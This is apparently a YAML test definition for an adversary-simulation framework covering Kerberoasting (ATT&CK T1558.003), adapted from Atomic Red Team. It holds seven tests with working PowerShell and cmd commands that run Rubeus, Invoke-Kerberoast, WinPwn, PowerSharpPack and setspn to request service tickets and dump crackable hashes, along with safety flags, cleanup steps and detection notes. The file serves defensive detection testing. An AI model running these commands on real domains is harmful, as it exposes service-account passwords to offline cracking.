@@ -1,0 +1,367 @@
+attack_technique: T1558.003
+display_name: 'Steal or Forge Kerberos Tickets: Kerberoasting'
+tactics:
+  - credential-access
+description: |
+  Adversaries request Kerberos service tickets for accounts with service principal names; part of each ticket is encrypted with the service account's password, so it can be cracked offline. Any domain user can do this, with setspn, .NET's KerberosRequestorSecurityToken, Rubeus, Invoke-Kerberoast or WinPwn.
+
+  Ticket hashes a test obtains are never stored in reports; files holding them are deleted afterwards.
+defenses:
+  - Long, random passwords or group managed service accounts for every account with an SPN.
+  - Disabling RC4 for Kerberos and alerting on bursts of 4769 events.
+tests:
+  - id: e193f6ef-aeef-4de8-bca6-caef3b1a00d9
+    name: Service tickets requested and printed as hashes with Invoke-Kerberoast
+    description: Loads Empire's Invoke-Kerberoast, which requests a service ticket for every account with an SPN and
+      prints them in a crackable format. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 3f987809-3681-43c8-bcd8-b3ff3a28533a
+      art_name: Request for service tickets
+      changes: Invoke-Kerberoast comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run
+        time); output is never stored; skipped unless domain-joined; success checks the function loaded and ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    dependencies:
+      - tool: invoke-kerberoast
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:invoke-kerberoast}")
+        if (-not (Get-Command Invoke-Kerberoast -ErrorAction SilentlyContinue)) { Write-Error "Invoke-Kerberoast did not load (blocked?)"; exit 1 }
+        try { Invoke-Kerberoast -ErrorAction Stop | Format-List } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: Invoke-Kerberoast requests the tickets.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs.
+      false_positives: Service tickets are requested constantly; the signal is one account requesting tickets for
+        many SPNs at once, or RC4 tickets where AES is the norm.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+
+  - id: 9389838f-8245-42ca-8eb6-1afee5c30212
+    name: Service tickets requested and saved with Rubeus kerberoast
+    description: Clears the user's ticket cache and runs Rubeus kerberoast, writing crackable ticket hashes to a file.
+      Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 14625569-6def-4497-99ac-8e7817105b55
+      art_name: Rubeus kerberoast
+      changes: Rubeus comes from the hash-pinned manifest at the commit ART uses; the hash file goes to a folder only
+        the user can read and is deleted in cleanup, which is verified; klist purge clears the user's own Kerberos
+        tickets, as in ART, so they are requested again on next use; skipped unless domain-joined; success checks
+        Rubeus wrote its file.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      flags:
+        description: Extra Rubeus switches.
+        type: string
+        default: ''
+    dependencies:
+      - tool: rubeus-art
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1558.003"
+        New-Item -ItemType Directory $d -Force | Out-Null
+        klist purge | Out-Null
+        & "#{tool:rubeus-art}" kerberoast #{flags} /outfile:"$d\rubeus_output.txt"
+        if (-not (Test-Path "$d\rubeus_output.txt")) { exit 1 }
+        exit 0
+    success_criteria: Rubeus writes the ticket hashes.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1558.003" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1558.003")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs. Rubeus.exe in process telemetry.
+      false_positives: Service tickets are requested constantly; the signal is one account requesting tickets for
+        many SPNs at once, or RC4 tickets where AES is the norm.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+
+  - id: 4167b24c-5cb6-47a6-8920-74439a73f178
+    name: Service principal names listed with setspn -Q
+    description: Lists every service principal name in the domain with setspn -T -Q */*, the first step in choosing
+      kerberoasting targets.
+    source:
+      type: art
+      art_guid: e6f4affd-d826-4871-9a62-6c9004b8fe06
+      art_name: Extract all accounts in use as SPN using setspn
+      changes: Skipped unless domain-joined; success checks setspn answered.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      domain_name:
+        description: Domain.
+        type: string
+        default: '%USERDNSDOMAIN%'
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: cmd
+      command: |
+        setspn -T #{domain_name} -Q */* || exit /b 1
+    success_criteria: setspn lists the SPNs.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs.
+      false_positives: Service tickets are requested constantly; the signal is one account requesting tickets for
+        many SPNs at once, or RC4 tickets where AES is the norm.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+
+  - id: f6e47186-8d54-4353-978a-5413cf892319
+    name: One service ticket requested with KerberosRequestorSecurityToken
+    description: Requests a service ticket for HTTP/<logon server> with .NET's KerberosRequestorSecurityToken, the
+      built-in way to request tickets for kerberoasting.
+    source:
+      type: art
+      art_guid: 988539bc-2ed7-4e62-aec6-7c5cf6680863
+      art_name: Request A Single Ticket via PowerShell
+      changes: Skipped unless domain-joined; success checks a token came back.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        Add-Type -AssemblyName System.IdentityModel
+        $ComputerFQDN = $env:LogonServer.TrimStart("\") + "." + $env:UserDnsDomain
+        $t = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList "HTTP/$ComputerFQDN"
+        $t | Format-List Id, ServicePrincipalName, ValidFrom, ValidTo
+        if (-not $t) { exit 1 }
+        exit 0
+    success_criteria: A service ticket is obtained.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs.
+      false_positives: Service tickets are requested constantly; the signal is one account requesting tickets for
+        many SPNs at once, or RC4 tickets where AES is the norm.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+
+  - id: 264868e4-1ec1-439a-b800-d73870dbac62
+    name: Service tickets requested for every SPN with setspn and KerberosRequestorSecurityToken
+    description: Lists every SPN with setspn and requests a service ticket for each with KerberosRequestorSecurityToken.
+    source:
+      type: art
+      art_guid: 902f4ed2-1aba-4133-90f2-cff6d299d6da
+      art_name: Request All Tickets via PowerShell
+      changes: Skipped unless domain-joined; failures for individual SPNs are counted rather than stopping the run;
+        success checks at least one ticket came back.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      domain_name:
+        description: Domain.
+        type: string
+        default: $env:USERDNSDOMAIN
+    dependencies:
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    execute:
+      shell: powershell
+      command: |
+        Add-Type -AssemblyName System.IdentityModel
+        $ok = 0
+        setspn.exe -T #{domain_name} -Q */* | Select-String "^CN" -Context 0,1 | ForEach-Object {
+          try { New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $_.Context.PostContext[0].Trim() | Out-Null; $ok++ } catch {}
+        }
+        Write-Output "$ok tickets requested"
+        if ($ok -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Service tickets are obtained for the SPNs.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs.
+      false_positives: Service tickets are requested constantly; the signal is one account requesting tickets for
+        many SPNs at once, or RC4 tickets where AES is the norm.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+
+  - id: 8edfa365-c54e-4e6a-9ada-71a6af1605c7
+    name: Kerberoasting with WinPwn
+    description: Loads WinPwn and runs Kerberoasting. WinPwn downloads further scripts from GitHub while it runs.
+      Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 78d10e20-c874-45f2-a9df-6fea0120ec27
+      art_name: WinPwn - Kerberoasting
+      changes: WinPwn comes from the hash-pinned manifest; runs in its own folder, which cleanup removes and verifies;
+        output is never stored; skipped unless domain-joined and GitHub is reachable; success checks the function
+        loaded and finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-kerberoasting" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-kerberoasting"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command Kerberoasting -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { Kerberoasting -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn runs Kerberoasting.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-kerberoasting" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-kerberoasting") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs. AMSI and 4104 show WinPwn.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+
+  - id: 3698b6ce-7464-4be4-bdf2-2854ce4468cb
+    name: Kerberoasting with Rubeus loaded through PowerSharpPack
+    description: Loads PowerSharpPack's Invoke-Rubeus and runs kerberoast in hashcat format. Output is not stored
+      in reports.
+    source:
+      type: art
+      art_guid: 29094950-2c96-4cbd-b5e4-f7c65079678f
+      art_name: WinPwn - PowerSharpPack - Kerberoasting Using Rubeus
+      changes: Invoke-Rubeus.ps1 comes from the hash-pinned manifest at a fixed commit (ART downloads master at run
+        time); output is never stored; skipped unless domain-joined; success checks the function loaded and ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    dependencies:
+      - tool: invoke-rubeus
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:invoke-rubeus}")
+        if (-not (Get-Command Invoke-Rubeus -ErrorAction SilentlyContinue)) { Write-Error "Invoke-Rubeus did not load (blocked?)"; exit 1 }
+        try { Invoke-Rubeus -Command "kerberoast /format:hashcat /nowrap" } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: Invoke-Rubeus runs kerberoast.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Many Kerberos service ticket requests (Security 4769) from one account in a short time, especially with
+        RC4 encryption (0x17); setspn -Q */* and LDAP queries for servicePrincipalName; Rubeus, Invoke-Kerberoast
+        and KerberosRequestorSecurityToken in process and script logs. AMSI and 4104 show PowerSharpPack's embedded
+        assemblies.
+      false_positives: Service tickets are requested constantly; the signal is one account requesting tickets for
+        many SPNs at once, or RC4 tickets where AES is the norm.
+    references:
+      - https://attack.mitre.org/techniques/T1558/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1558.003/T1558.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/PowerSharpPack
